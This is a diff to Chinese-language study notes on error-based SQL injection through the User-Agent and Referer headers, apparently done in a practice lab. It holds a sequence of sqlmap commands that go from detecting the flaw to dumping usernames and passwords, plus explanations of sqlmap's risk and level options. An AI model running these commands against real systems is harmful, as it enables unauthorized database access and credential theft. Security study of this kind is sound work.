@@ -411,7 +411,35 @@ B. 分段全拿
 
 ### ^HTTP头Uagent字段 报错注入
 
+(1) 常规前端测试无回显，登录成功时显示`Your User Agent is: *****`
+
+(2) 使用BurpSuite抓取post请求头表单，把user agent内容改为 `'` 有报错回显，说明存在注入点
+
+`You have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near '172.237.233.207', 'admin')' at line 1`
+
+(3) ^把请求头内容复制保存到txt文件中,把user agent内容改为 `*`
+
+(4) 使用sqlmap自动注入，原理基本一致
+
+注意添加`--risk 3` `--level 5` `--batch `字段，见补充内容 21
+
+`sqlmap.py -r C:\Users\admin\Desktop\1.txt --risk 3 --level 5 --batch`
+
+`sqlmap.py -r C:\Users\admin\Desktop\1.txt --risk 3 --level 5 --batch --current-db`
+
+`sqlmap.py -r C:\Users\admin\Desktop\1.txt --risk 3 --level 5 --batch --tables -D "security"`
+
+`sqlmap.py -r C:\Users\admin\Desktop\1.txt --risk 3 --level 5 --batch --columns -T "users" -D "security"`
+
+`sqlmap.py -r C:\Users\admin\Desktop\1.txt --risk 3 --level 5 --batch --dump -C "id,username,password" -T "users" -D "security"`
+
 ### ^HTTP头Referer字段 报错注入
+
+与user agent字段注入原理相同
+
+报错回显`You have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near '172.237.233.207')' at line 1`
+
+其他注入过程一致
 
 ## SQL数据库的补充知识
 ### (一) 基础字符部分
@@ -530,8 +558,35 @@ XPath 语法非法 → 抛错，错误信息里带 XPath 原文 (最后这一条
 
 把 `select database()` 塞进了XPath的位置，它一定会被sql执行，但XPath校验失败，报错把 ~security 原样带出来
 
+21. `--risk 3` `--level 5` `--batch `
 
+`--risk x`
 
+--risk：控制启用多大风险的测试
 
+risk	含义
 
+1（默认）	低风险测试，绝大多数 error-based（报错）payload 属于这一档
+
+2	加入重时间盲注（BENCHMARK、大笛卡尔积等），可能使数据库 CPU 满载
+
+3	加入 OR 型测试（' OR '1'='1 这类），如果注入点位于 UPDATE/DELETE 的 WHERE 子句中，就可能修改整表数据
+
+`--level x`
+
+sqlmap 把请求拆成多个候选注入点，--level 决定这些候选注入点的范围（等级越高，覆盖越多）：
+
+level	新增的测试位置
+
+1（默认）	GET / POST 参数
+
+2	+ Cookie
+
+3	+ User-Agent、Referer ← UA 注入从这一级开始
+
+5	+ Host，并启用 payload 库中 level 2~5 的测试条目和更多 boundary（闭合方式）
+
+`--batch `
+
+--batch 只是“全部用默认答案、不交互”。
 
